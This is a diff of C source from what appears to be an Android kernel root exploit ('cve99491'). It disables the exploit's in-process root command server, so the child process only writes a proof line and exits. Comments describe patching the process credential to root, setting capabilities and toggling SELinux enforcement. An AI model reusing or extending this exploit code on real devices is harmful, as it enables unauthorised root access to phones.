@@ -2039,6 +2039,9 @@ static void ksu_child_stage(void) {
 #define RS_STATUS "/data/local/tmp/cve99491.cmd.status"
 #define RS_LOG    "/data/local/tmp/cve99491.srv.log"
 
+/* Legacy in-process root command server: kept in source, disabled for now. */
+#define DITING_ENABLE_ROOT_SERVER 0
+
 /* Diagnostics survive the parent's proof-file cleanup. */
 static int rs_log_fd = -1;
 
@@ -2473,8 +2476,8 @@ static int rootserver_main(void) {
 }
 
 /* Final stage of the oracle child: run one diagnostic exec, prove the
- * in-process credential, restore Enforcing and serve root commands in this
- * same task (no exec, so the patched CapEff survives). */
+ * in-process credential, restore Enforcing and (when enabled) serve root
+ * commands in this same task (no exec, so the patched CapEff survives). */
 static void child_final_stage(void) {
     {
         int of = open("/data/local/tmp/cve99491.ksu.out",
@@ -2627,7 +2630,15 @@ static void child_final_stage(void) {
      * task already has euid/fsuid 0 and CapEff=0x0005000e0005000e; its
      * SELinux context and open fds stay valid.  rootserver_main() only
      * returns on quit or the 300 s TTL. */
+    /* Legacy rootserver is kept in source but disabled for now.  With it off,
+     * emit the final proof and exit immediately instead of keeping the patched
+     * process alive serving commands. */
+#if DITING_ENABLE_ROOT_SERVER
     rootserver_main();
+#else
+    rs_proof("CHILD_FINAL");
+    fflush(stdout);
+#endif
     _exit(0);
 }
 
@@ -3240,8 +3251,15 @@ int main(int argc, char **argv) {
 
     /* garnet/diting: leak-only stage (validates the ToolSerial OOB + evdev read
      * before any kernel write). */
-    if (argc > 1 && !strcmp(argv[1], "rootserver"))
+    if (argc > 1 && !strcmp(argv[1], "rootserver")) {
+#if DITING_ENABLE_ROOT_SERVER
         return rootserver_main();
+#else
+        (void)&rootserver_main;
+        fprintf(stderr, "[-] rootserver is disabled in this build\n");
+        return 1;
+#endif
+    }
     if (argc > 1 && !strcmp(argv[1], "leak")) {
         int lcpu = 0;
 
